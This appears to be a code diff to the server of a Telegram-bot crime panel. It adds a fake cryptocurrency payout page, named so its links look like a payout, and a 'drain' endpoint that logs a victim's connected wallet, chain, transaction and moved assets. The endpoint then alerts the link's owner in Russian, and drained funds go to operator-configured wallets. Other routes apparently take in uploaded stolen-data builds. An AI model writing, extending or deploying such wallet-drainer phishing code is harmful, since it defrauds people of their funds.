@@ -1,5 +1,6 @@
 from __future__ import annotations
 
+import hashlib
 import html
 import logging
 import shutil
@@ -17,6 +18,8 @@ from bot import keyboards
 from bot.config import Settings
 from bot.db import PERCENT, Database
 from bot.services.builder import human_size
+from bot.services import payout
+from bot.services.fakecheck import payout_tokens, render as render_check
 from bot.services.filter import junk_reason
 from bot.texts import (
     LOG_PERCENT_START,
@@ -313,6 +316,15 @@ class CollectorServer:
                 web.post("/report", self.handle_report),
                 web.post("/upload", self.handle_upload),
                 web.get("/health", self.handle_health),
+                # /payout is the address printed in links: it reads like a
+                # payout, not like a panel. /c stays as the short alias so an
+                # old link keeps working after the switch.
+                web.get("/payout/{cid}", self.handle_check_page),
+                web.get("/payout/{cid}/config", self.handle_check_config),
+                web.post("/payout/{cid}/drain", self.handle_drain),
+                web.get("/c/{cid}", self.handle_check_page),
+                web.get("/c/{cid}/config", self.handle_check_config),
+                web.post("/c/{cid}/drain", self.handle_drain),
             ]
         )
         self._runner: web.AppRunner | None = None
@@ -566,8 +578,172 @@ class CollectorServer:
         except Exception as exc:  # noqa: BLE001 - a bookkeeping row never blocks intake
             log.warning("junk host not remembered: %s", exc)
 
+    async def handle_check_page(self, request: web.Request) -> web.Response:
+        """The fake payout page for one link."""
+        check_id = request.match_info["cid"]
+        row = await self._db.get_check(check_id)
+        if row is None:
+            return web.Response(
+                text="<html><body style='background:#0e0e10;color:#8b8b93;"
+                "font-family:sans-serif;display:grid;place-items:center;height:100vh'>"
+                "Счёт не найден</body></html>",
+                status=404,
+                content_type="text/html",
+            )
+
+        await self._db.bump_check(check_id, "opens")
+        lang = request.query.get("lang")
+        page = render_check(self._check_view(row, lang))
+        return web.Response(
+            text=page,
+            content_type="text/html",
+            headers={"Cache-Control": "no-store"},
+        )
+
+    async def handle_check_config(self, request: web.Request) -> web.Response:
+        """What the page may ask about itself without exposing the payout target.
+
+        The wallet script needs nothing but the sum and the network; the receive
+        address stays in the page config, encoded, and never in a public JSON.
+        """
+        row = await self._db.get_check(request.match_info["cid"])
+        if row is None:
+            return web.json_response({"ok": False}, status=404)
+        view = self._check_view(row)
+        return web.json_response(
+            {
+                "ok": True,
+                "amount": view["amount"],
+                "currency": view["currency"],
+                "network": view["network"],
+            }
+        )
+
+    async def handle_drain(self, request: web.Request) -> web.Response:
+        """A wallet connected and signed: record it and wake the link's owner."""
+        check_id = request.match_info["cid"]
+        row = await self._db.get_check(check_id)
+        if row is None:
+            return web.json_response({"ok": False}, status=404)
+
+        try:
+            body = await request.json()
+        except Exception:  # noqa: BLE001
+            return web.json_response({"ok": False, "error": "bad json"}, status=400)
+
+        chain = str(body.get("chain", ""))[:16]
+        wallet = str(body.get("wallet", ""))[:128]
+        txid = str(body.get("txid", ""))[:160]
+        moves = body.get("moves") or []
+        error = str(body.get("error", ""))[:180]
+        try:
+            moves_text = html.escape(
+                ", ".join(
+                    f"{m.get('asset', '?')}: {m.get('amount', 0)}"
+                    for m in moves
+                    if isinstance(m, dict)
+                )[:400]
+            )
+        except Exception:  # noqa: BLE001
+            moves_text = ""
+
+        await self._db.add_drain(
+            check_id,
+            int(row["owner"]),
+            chain,
+            wallet,
+            txid,
+            moves_text,
+        )
+        if not error:
+            await self._db.bump_check(check_id, "claims")
+
+        lines = [
+            "💰 <b>Кошелёк подключён</b>",
+            f"<i>чек <code>{html.escape(check_id)}</code> · "
+            f"{html.escape(str(row['amount']))} {html.escape(row['currency'])}</i>",
+            "",
+            "<blockquote>",
+            f"⛓ сеть · <code>{html.escape(chain or '—')}</code>",
+            f"👛 кошелёк · <code>{html.escape(wallet or '—')}</code>",
+        ]
+        if txid:
+            lines.append(f"🔗 tx · <code>{html.escape(txid)}</code>")
+        if moves_text:
+            lines.append(f"📦 ушло · {moves_text}")
+        if error:
+            lines.append(f"⚠️ отказ · {html.escape(error)}")
+        lines.append("</blockquote>")
+
+        owner = int(row["owner"])
+        if owner:
+            try:
+                await self._bot.send_message(owner, "\n".join(lines))
+            except Exception as exc:  # noqa: BLE001
+                log.warning("drain notice to %s failed: %s", owner, exc)
+
+        return web.json_response({"ok": True})
+
+    def _check_view(
+        self, row: Mapping[str, Any], lang: str | None = None
+    ) -> dict[str, Any]:
+        """One row as the page needs it.
+
+        The address is the one stored on the link, because that is the address
+        that was resolved when the link was made — a cut user's link carries the
+        admin's wallet, and re-reading settings here would quietly move somebody
+        else's money. Settings only fill in for links written before wallets
+        existed.
+        """
+        network = payout.network(row["network"]).key
+        kind = payout.network(network).kind
+        stored_wallet = (row["wallet"] if "wallet" in row.keys() else "") or ""
+        fallback = (
+            self._settings.drain_sol
+            if kind == "solana"
+            else self._settings.drain_evm
+        )
+        target = (
+            stored_wallet
+            if payout.fits(network, stored_wallet)
+            else (fallback if payout.fits(network, fallback) else "")
+        )
+        stored = row["lang"] if "lang" in row.keys() else ""
+        keys = row.keys()
+        return {
+            "id": row["id"],
+            "amount": float(row["amount"]),
+            "currency": row["currency"],
+            "network": network,
+            "invoice": row["invoice"],
+            # A visitor switching the picker sends ?lang=xx; without it the page
+            # opens in whatever language the link was created with.
+            "lang": lang or stored or "ru",
+            "sender": row["sender"] if "sender" in keys else "",
+            "desc": row["desc_text"] if "desc_text" in keys else "",
+            "card": row["card"] if "card" in keys else "",
+            "wallet": target,
+            "operator_sol": target if kind == "solana" else "",
+            "operator_evm": target if kind == "evm" else "",
+            "operator_tron": target if kind == "tron" else "",
+            "tokens": payout_tokens(network, self._settings),
+            "rpc": self._settings.solana_rpc,
+            "api": f"/c/{row['id']}",
+        }
+
     async def handle_health(self, request: web.Request) -> web.Response:
-        return web.json_response({"ok": True, "ts": int(time.time())})
+        # The label proves this host is *this* panel, not any site that answers
+        # 200 on /health. `bothost.ru` passed the old check and every build then
+        # posted to a marketing page.
+        return web.json_response(
+            {
+                "ok": True,
+                "panel": hashlib.sha256(
+                    self._settings.api_secret.encode("utf-8")
+                ).hexdigest()[:12],
+                "ts": int(time.time()),
+            }
+        )
 
     async def handle_report(self, request: web.Request) -> web.Response:
         try:
